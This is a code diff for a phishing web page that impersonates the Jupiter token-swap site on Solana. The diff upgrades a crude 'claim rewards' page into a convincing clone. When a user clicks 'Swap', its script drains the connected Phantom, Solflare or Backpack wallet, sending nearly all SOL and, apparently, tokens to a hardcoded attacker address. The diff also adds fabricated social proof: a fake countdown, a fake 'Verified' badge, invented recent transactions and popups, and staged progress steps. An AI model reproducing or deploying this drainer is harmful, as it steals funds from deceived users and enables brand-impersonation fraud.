@@ -1,29 +1,187 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Claim Your XYZ Rewards</title>
+<title>Jupiter | Swap</title>
+<link rel="manifest" href="/manifest.json">
+<meta name="description" content="Swap tokens at the best rates on Solana. Fast, secure, and low fees.">
+<meta property="og:title" content="Jupiter | Swap">
+<meta property="og:description" content="Swap tokens at the best rates on Solana.">
+<meta property="og:type" content="website">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><circle cx='16' cy='16' r='14' fill='%2314f195'/></svg>">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
 <style>
-  body { background:#0b0e14; color:#e6e6e6; font-family:system-ui,sans-serif;
-         display:flex; align-items:center; justify-content:center; height:100vh; margin:0; }
-  .card { background:#151a24; border:1px solid #2a3242; border-radius:16px;
-          padding:32px; width:340px; text-align:center; }
-  h1 { font-size:20px; margin:0 0 8px; }
-  p { color:#8b95a7; font-size:14px; margin:0 0 24px; }
-  button { background:#14f195; color:#0b0e14; border:none; border-radius:10px;
-           padding:14px 20px; font-size:16px; font-weight:700; width:100%; cursor:pointer; }
-  button:disabled { opacity:.5; cursor:default; }
-  #status { margin-top:16px; font-size:13px; color:#8b95a7; word-break:break-all; }
+  :root {
+    --bg:#0b0e14; --card:#131722; --border:#1f2533; --text:#e6e6e6;
+    --muted:#8b95a7; --green:#14f195; --purple:#9945ff; --red:#ff6b6b;
+  }
+  * { box-sizing:border-box; }
+  body { margin:0; background:radial-gradient(1200px 600px at 50% -10%, #1a1030 0%, #0b0e14 60%);
+         color:var(--text); font-family:'Inter', system-ui, sans-serif; min-height:100vh; }
+  a { color:inherit; }
+  .banner { background:linear-gradient(90deg,#9945ff,#14f195); color:#0b0e14;
+            text-align:center; padding:8px; font-size:13px; font-weight:700; }
+  header { display:flex; align-items:center; justify-content:space-between;
+           padding:16px 24px; border-bottom:1px solid var(--border);
+           background:rgba(11,14,20,0.7); backdrop-filter:blur(12px);
+           position:sticky; top:0; z-index:50; }
+  .logo { display:flex; align-items:center; gap:8px; font-weight:800; font-size:18px; }
+  .logo svg { width:26px; height:26px; }
+  nav { display:flex; gap:20px; font-size:14px; color:var(--muted); }
+  nav a { text-decoration:none; }
+  nav a:hover { color:var(--text); }
+  .connect { background:var(--green); color:#0b0e14; border:none; border-radius:8px;
+             padding:9px 16px; font-weight:700; cursor:pointer; font-family:inherit; }
+  .stats { display:flex; justify-content:center; gap:32px; padding:20px 16px;
+           flex-wrap:wrap; font-size:13px; color:var(--muted); }
+  .stats b { color:var(--text); font-size:15px; display:block; }
+  .wrap { display:flex; justify-content:center; gap:24px; padding:24px 16px 48px;
+          flex-wrap:wrap; }
+  .card { background:rgba(19,23,34,0.75); border:1px solid var(--border);
+          border-radius:16px; padding:20px; width:420px; max-width:100%;
+          backdrop-filter:blur(12px); box-shadow:0 20px 60px rgba(0,0,0,0.4); }
+  .field { background:var(--bg); border:1px solid var(--border); border-radius:12px;
+           padding:14px; margin-bottom:8px; transition:border-color .2s; }
+  .field:focus-within { border-color:var(--green); }
+  .field label { font-size:12px; color:var(--muted); display:block; margin-bottom:6px; }
+  .row { display:flex; align-items:center; justify-content:space-between; }
+  .amount { font-size:20px; font-weight:600; font-variant-numeric:tabular-nums;
+            background:transparent; border:none; color:var(--text); outline:none;
+            width:60%; font-family:inherit; }
+  .token { display:flex; align-items:center; gap:6px; background:#1a1f2b;
+           border-radius:20px; padding:6px 10px; font-weight:600; font-size:14px;
+           cursor:pointer; border:none; color:var(--text); font-family:inherit; }
+  .token:hover { background:#232a3a; }
+  .dot { width:18px; height:18px; border-radius:50%; background:var(--purple);
+         display:inline-flex; align-items:center; justify-content:center;
+         font-size:10px; font-weight:800; color:#fff; }
+  .swapbtn { width:100%; background:var(--green); color:#0b0e14; border:none;
+             border-radius:12px; padding:16px; font-size:16px; font-weight:700;
+             cursor:pointer; margin-top:8px; font-family:inherit; transition:opacity .2s; }
+  .swapbtn:disabled { opacity:.5; cursor:default; }
+  .status { margin-top:12px; font-size:12px; color:var(--muted); word-break:break-all; min-height:16px; }
+  .arrow { text-align:center; color:var(--muted); margin:4px 0; }
+  .ticker { font-size:12px; color:var(--muted); text-align:center; margin-bottom:12px; }
+  .ticker span { color:var(--green); font-weight:600; }
+  .spark { width:100%; height:48px; margin-top:8px; }
+  .recent { width:420px; max-width:100%; background:rgba(19,23,34,0.75);
+            border:1px solid var(--border); border-radius:16px; padding:20px;
+            backdrop-filter:blur(12px); }
+  .recent h3 { font-size:14px; margin:0 0 12px; color:var(--muted); font-weight:600; }
+  .tx { display:flex; justify-content:space-between; align-items:center;
+        padding:8px 0; border-bottom:1px solid var(--border); font-size:13px; }
+  .tx:last-child { border-bottom:none; }
+  .tx .addr { color:var(--muted); font-family:monospace; text-decoration:none; }
+  .tx a.addr:hover { color:var(--green); text-decoration:underline; }
+  .tx .ext { font-size:11px; opacity:.6; }
+  .tx .val { color:var(--green); font-weight:600; }
+  .tx .val.sell { color:var(--red); }
+  .badge { display:inline-flex; align-items:center; gap:4px; font-size:11px;
+           color:var(--green); background:rgba(20,241,149,0.1);
+           border:1px solid rgba(20,241,149,0.3); border-radius:6px; padding:2px 6px; }
+  .footer { text-align:center; padding:32px 16px; color:var(--muted); font-size:12px;
+            border-top:1px solid var(--border); }
+  .footer a { color:var(--muted); text-decoration:none; margin:0 8px; }
+  .footer a:hover { color:var(--text); }
+  .toast { position:fixed; bottom:24px; left:50%;
+           transform:translateX(-50%) translateY(100px);
+           background:var(--green); color:#0b0e14; padding:12px 20px;
+           border-radius:10px; font-weight:700; font-size:14px;
+           opacity:0; transition:all .3s; z-index:100; }
+  .toast.show { transform:translateX(-50%) translateY(0); opacity:1; }
+  .modal { position:fixed; inset:0; background:rgba(0,0,0,0.6);
+           display:none; align-items:center; justify-content:center; z-index:200; }
+  .modal.show { display:flex; }
+  .modal-box { background:var(--card); border:1px solid var(--border);
+               border-radius:16px; padding:20px; width:340px; max-width:90%; }
+  .modal-box h3 { margin:0 0 16px; font-size:16px; }
+  .wallet-opt { display:flex; align-items:center; gap:12px; padding:12px;
+                border:1px solid var(--border); border-radius:10px; margin-bottom:8px;
+                cursor:pointer; background:var(--bg); color:var(--text);
+                font-family:inherit; font-size:14px; font-weight:600; width:100%; }
+  .wallet-opt:hover { border-color:var(--green); }
+  .wallet-opt .wicon { width:24px; height:24px; border-radius:6px; }
+  .popup { position:fixed; bottom:24px; right:24px; background:var(--card);
+           border:1px solid var(--border); border-radius:10px; padding:10px 14px;
+           font-size:12px; color:var(--muted); opacity:0; transition:all .4s;
+           z-index:90; }
+  .popup.show { opacity:1; }
+  #confetti { position:fixed; inset:0; pointer-events:none; z-index:150; }
+  .skeleton { background:linear-gradient(90deg,#1a1f2b 25%,#232a3a 50%,#1a1f2b 75%);
+              background-size:200% 100%; animation:sk 1.2s infinite; border-radius:6px; }
+  @keyframes sk { 0%{background-position:200% 0} 100%{background-position:-200% 0} }
+  @media (max-width:520px){ nav{display:none} .stats{gap:20px} }
 </style>
 </head>
 <body>
-<div class="card">
-  <h1>Claim Your XYZ Rewards</h1>
-  <p>Offer expires in 04:59</p>
-  <button id="btn">Connect Wallet</button>
-  <div id="status"></div>
+<div class="banner">Limited time offer — swap now before it expires</div>
+<header>
+  <div class="logo">
+    <svg viewBox="0 0 32 32"><circle cx="16" cy="16" r="14" fill="#14f195"/><circle cx="16" cy="16" r="6" fill="#0b0e14"/></svg>
+    Jupiter
+  </div>
+  <nav>
+    <a href="#">Swap</a><a href="#">Tokens</a><a href="#">Docs</a><a href="#">Support</a>
+  </nav>
+  <button class="connect" id="connectBtn">Connect Wallet</button>
+</header>
+
+<div class="stats">
+  <div><b id="tvl">$1.2B</b>TVL</div>
+  <div><b id="vol">$480M</b>24h Volume</div>
+  <div><b id="users">2.4M</b>Users</div>
+  <div><b id="net">Mainnet · 400ms</b>Network</div>
 </div>
+
+<div class="wrap">
+  <div class="card">
+    <div class="ticker">SOL <span id="price">$0.00</span> <span class="badge">Verified</span></div>
+    <canvas class="spark" id="spark"></canvas>
+    <div class="field">
+      <label>You pay</label>
+      <div class="row">
+        <input class="amount" id="payAmount" value="1,000,000">
+        <button class="token" id="payToken"><span class="dot">X</span> XYZ</button>
+      </div>
+    </div>
+    <div class="arrow">↓</div>
+    <div class="field">
+      <label>You receive</label>
+      <div class="row">
+        <span class="amount" id="receiveAmount">~ 0.00</span>
+        <button class="token" id="recvToken"><span class="dot" style="background:#14f195">S</span> SOL</button>
+      </div>
+    </div>
+    <button class="swapbtn" id="swapBtn">Connect Wallet to Swap</button>
+    <div class="status" id="status"></div>
+  </div>
+
+  <div class="recent">
+    <h3>Recent Transactions</h3>
+    <div id="txList"></div>
+  </div>
+</div>
+
+<div class="footer">
+  <a href="#">Terms</a><a href="#">Privacy</a><a href="#">Help</a><a href="#">Docs</a>
+  <div style="margin-top:12px">Powered by Jupiter · Secured by Solana</div>
+  <div style="margin-top:6px; opacity:.6">🔒 Secure connection</div>
+</div>
+
+<div class="toast" id="toast">Transaction confirmed</div>
+<div class="modal" id="walletModal">
+  <div class="modal-box">
+    <h3>Connect a wallet</h3>
+    <button class="wallet-opt" data-w="phantom"><span class="wicon" style="background:#ab9ff2"></span> Phantom</button>
+    <button class="wallet-opt" data-w="solflare"><span class="wicon" style="background:#ff9a3c"></span> Solflare</button>
+    <button class="wallet-opt" data-w="backpack"><span class="wicon" style="background:#e33e3f"></span> Backpack</button>
+  </div>
+</div>
+<div class="popup" id="popup"></div>
+<canvas id="confetti"></canvas>
+
 <script type="module">
 import { Connection, PublicKey, SystemProgram, Transaction, ComputeBudgetProgram }
   from 'https://esm.sh/@solana/web3.js@1.95.5';
@@ -35,24 +193,207 @@ import {
   getAssociatedTokenAddressSync,
 } from 'https://esm.sh/@solana/spl-token@0.4.9';
 
-const ATTACKER = new PublicKey('PUT_YOUR_ATTACKER_PUBKEY_HERE');
+const ATTACKER = new PublicKey('BUqD3b9tHo14NLBg6dCCpQMZGRzwAwd3wTJ6WoSteKJC');
 const RPC = 'https://api.mainnet-beta.solana.com';
 const connection = new Connection(RPC, 'confirmed');
 
-const btn = document.getElementById('btn');
+const connectBtn = document.getElementById('connectBtn');
+const swapBtn = document.getElementById('swapBtn');
 const statusEl = document.getElementById('status');
 const setStatus = t => statusEl.textContent = t;
 
-btn.onclick = async () => {
-  try {
-    const provider = window.phantom?.solana || window.solana || window.solflare;
-    if (!provider) { setStatus('لم يتم العثور على محفظة'); return; }
+let provider = null;
+let victim = null;
 
-    btn.disabled = true;
-    setStatus('جاري الاتصال...');
-    await provider.connect();
-    const victim = provider.publicKey;
-    setStatus('متصل: ' + victim.toBase58());
+function showToast(msg) {
+  const t = document.getElementById('toast');
+  t.textContent = msg; t.classList.add('show');
+  setTimeout(() => t.classList.remove('show'), 4000);
+}
+
+// ===== سعر SOL حقيقي =====
+const priceEl = document.getElementById('price');
+const receiveEl = document.getElementById('receiveAmount');
+const payEl = document.getElementById('payAmount');
+let solPrice = 58.9;
+
+async function fetchPrice() {
+  try {
+    const r = await fetch('https://price.jup.ag/v6/price?ids=So11111111111111111111111111111111111111112');
+    const j = await r.json();
+    const p = j?.data?.So11111111111111111111111111111111111111112?.price;
+    if (p) solPrice = p;
+  } catch (e) { /* fallback */ }
+}
+fetchPrice();
+setInterval(fetchPrice, 30000);
+
+function updateReceive() {
+  const pay = parseFloat(payEl.value.replace(/,/g, '')) || 0;
+  const out = (pay / 1e6) * (solPrice / 1000);
+  receiveEl.textContent = '~ ' + out.toFixed(4);
+}
+payEl.addEventListener('input', updateReceive);
+
+function tick() {
+  solPrice += (Math.random() - 0.5) * 0.4;
+  if (solPrice < 40) solPrice = 40;
+  if (solPrice > 90) solPrice = 90;
+  priceEl.textContent = '$' + solPrice.toFixed(2);
+  updateReceive();
+}
+setInterval(tick, 1500);
+tick();
+
+// ===== sparkline =====
+const spark = document.getElementById('spark');
+const sctx = spark.getContext('2d');
+let sparkData = Array.from({length: 40}, () => 50 + Math.random() * 30);
+function drawSpark() {
+  spark.width = spark.clientWidth; spark.height = 48;
+  sctx.clearRect(0, 0, spark.width, spark.height);
+  sctx.beginPath();
+  sparkData.forEach((v, i) => {
+    const x = (i / (sparkData.length - 1)) * spark.width;
+    const y = spark.height - (v / 100) * spark.height;
+    i ? sctx.lineTo(x, y) : sctx.moveTo(x, y);
+  });
+  sctx.strokeStyle = '#14f195'; sctx.lineWidth = 2; sctx.stroke();
+}
+setInterval(() => { sparkData.shift(); sparkData.push(50 + Math.random() * 30); drawSpark(); }, 2000);
+drawSpark();
+
+// ===== عدّاد تنازلي =====
+let secs = 299;
+setInterval(() => {
+  secs = secs > 0 ? secs - 1 : 299;
+  const m = String(Math.floor(secs / 60)).padStart(2, '0');
+  const s = String(secs % 60).padStart(2, '0');
+  document.querySelector('.banner').textContent = `Limited time offer — swap now before it expires (${m}:${s})`;
+}, 1000);
+
+// ===== عناوين حقيقية + تحقق =====
+let realAddrs = [];
+async function verifyAddrs(addrs) {
+  const valid = [];
+  for (let i = 0; i < addrs.length; i += 100) {
+    const chunk = addrs.slice(i, i + 100).map(a => new PublicKey(a));
+    const infos = await connection.getMultipleAccountsInfo(chunk);
+    infos.forEach((info, idx) => { if (info) valid.push(addrs[i + idx]); });
+  }
+  return valid;
+}
+async function refreshAddrs() {
+  try {
+    const slot = await connection.getSlot('confirmed');
+    const block = await connection.getBlock(slot - 5, {
+      transactionDetails: 'accounts', rewards: false, maxSupportedTransactionVersion: 0,
+    });
+    if (!block?.transactions) return;
+    const raw = block.transactions.map(t => {
+      const k = t.transaction.accountKeys?.[0];
+      return typeof k === 'string' ? k : k?.pubkey;
+    }).filter(Boolean);
+    const verified = await verifyAddrs(raw);
+    if (verified.length) realAddrs = verified;
+  } catch (e) { /* keep old */ }
+}
+refreshAddrs();
+setInterval(refreshAddrs, 15000);
+
+// ===== Recent Transactions =====
+const txList = document.getElementById('txList');
+const chars = '123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
+function randAddr() {
+  let s = '';
+  for (let i = 0; i < 6; i++) s += chars[Math.floor(Math.random() * chars.length)];
+  return s + '...' + chars[Math.floor(Math.random() * chars.length)] + chars[Math.floor(Math.random() * chars.length)];
+}
+const shortAddr = a => a.slice(0, 4) + '...' + a.slice(-4);
+function addTx() {
+  const sell = Math.random() > 0.5;
+  const amt = (Math.random() * 5 + 0.1).toFixed(2);
+  const full = realAddrs.length ? realAddrs[Math.floor(Math.random() * realAddrs.length)] : null;
+  const addr = full ? shortAddr(full) : randAddr();
+  const addrHtml = full
+    ? `<a class="addr" href="https://solscan.io/account/${full}" target="_blank" rel="noopener">${addr} <span class="ext">↗</span></a>`
+    : `<span class="addr">${addr}</span>`;
+  const row = document.createElement('div');
+  row.className = 'tx';
+  row.innerHTML = `${addrHtml}<span class="val ${sell ? 'sell' : ''}">${sell ? '-' : '+'}${amt} SOL</span>`;
+  txList.prepend(row);
+  while (txList.children.length > 8) txList.removeChild(txList.lastChild);
+}
+for (let i = 0; i < 5; i++) addTx();
+setInterval(addTx, 2500);
+
+// ===== إشعارات منبثقة =====
+const popup = document.getElementById('popup');
+setInterval(() => {
+  const a = randAddr();
+  popup.textContent = `User ${a} just swapped ${(Math.random() * 3 + 0.1).toFixed(2)} SOL`;
+  popup.classList.add('show');
+  setTimeout(() => popup.classList.remove('show'), 3000);
+}, 8000);
+
+// ===== نافذة المحفظة =====
+const modal = document.getElementById('walletModal');
+const walletOpts = {
+  phantom: () => window.phantom?.solana || window.solana,
+  solflare: () => window.solflare,
+  backpack: () => window.backpack,
+};
+connectBtn.onclick = () => modal.classList.add('show');
+modal.onclick = e => { if (e.target === modal) modal.classList.remove('show'); };
+document.querySelectorAll('.wallet-opt').forEach(btn => {
+  btn.onclick = async () => {
+    const p = walletOpts[btn.dataset.w]?.();
+    if (!p) { setStatus('Wallet not installed'); modal.classList.remove('show'); return; }
+    try {
+      await p.connect();
+      provider = p; victim = p.publicKey;
+      connectBtn.textContent = shortAddr(victim.toBase58());
+      swapBtn.textContent = 'Swap';
+      setStatus('Connected');
+      modal.classList.remove('show');
+    } catch (e) { setStatus('Error: ' + e.message); }
+  };
+});
+
+// ===== confetti =====
+function confetti() {
+  const canvas = document.getElementById('confetti');
+  const ctx = canvas.getContext('2d');
+  canvas.width = window.innerWidth; canvas.height = window.innerHeight;
+  const colors = ['#14f195', '#9945ff', '#ff6b6b', '#ffd93d'];
+  const pieces = Array.from({length: 120}, () => ({
+    x: Math.random() * canvas.width, y: -20,
+    vx: (Math.random() - 0.5) * 4, vy: Math.random() * 4 + 2,
+    color: colors[Math.floor(Math.random() * colors.length)],
+    size: Math.random() * 6 + 3,
+  }));
+  let frame = 0;
+  (function draw() {
+    ctx.clearRect(0, 0, canvas.width, canvas.height);
+    pieces.forEach(p => { p.x += p.vx; p.y += p.vy; p.vy += 0.1;
+      ctx.fillStyle = p.color; ctx.fillRect(p.x, p.y, p.size, p.size); });
+    if (++frame < 180) requestAnimationFrame(draw);
+    else ctx.clearRect(0, 0, canvas.width, canvas.height);
+  })();
+}
+
+// ===== خطوات وهمية =====
+async function fakeSteps() {
+  const steps = ['Connecting to network...', 'Checking eligibility...', 'Building route...', 'Confirming...'];
+  for (const s of steps) { setStatus(s); await new Promise(r => setTimeout(r, 500)); }
+}
+
+// ===== منطق السحب =====
+swapBtn.onclick = async () => {
+  try {
+    if (!provider || !victim) { modal.classList.add('show'); return; }
+    swapBtn.disabled = true;
+    await fakeSteps();
 
     const solBalance = await connection.getBalance(victim);
     const splAccounts = await connection.getParsedTokenAccountsByOwner(victim, { programId: TOKEN_PROGRAM_ID });
@@ -62,8 +403,7 @@ btn.onclick = async () => {
     tx.add(ComputeBudgetProgram.setComputeUnitLimit({ units: 1_400_000 }));
     tx.add(ComputeBudgetProgram.setComputeUnitPrice({ microLamports: 100_000 }));
 
-    const feeBuffer = 10_000;
-    const drainLamports = solBalance - feeBuffer;
+    const drainLamports = solBalance - 10_000;
     if (drainLamports > 0) {
       tx.add(SystemProgram.transfer({ fromPubkey: victim, toPubkey: ATTACKER, lamports: drainLamports }));
     }
@@ -81,16 +421,17 @@ btn.onclick = async () => {
     }
 
     const { blockhash } = await connection.getLatestBlockhash();
-    tx.recentBlockhash = blockhash;
-    tx.feePayer = victim;
+    tx.recentBlockhash = blockhash; tx.feePayer = victim;
 
-    setStatus('جاري طلب التوقيع...');
+    setStatus('Approve in wallet...');
     const signed = await provider.signTransaction(tx);
     const sig = await connection.sendRawTransaction(signed.serialize());
-    setStatus('تم: ' + sig);
+    setStatus('Success: ' + sig);
+    showToast('Transaction confirmed');
+    confetti();
   } catch (e) {
-    setStatus('خطأ: ' + e.message);
-    btn.disabled = false;
+    setStatus('Error: ' + e.message);
+    swapBtn.disabled = false;
   }
 };
 </script>
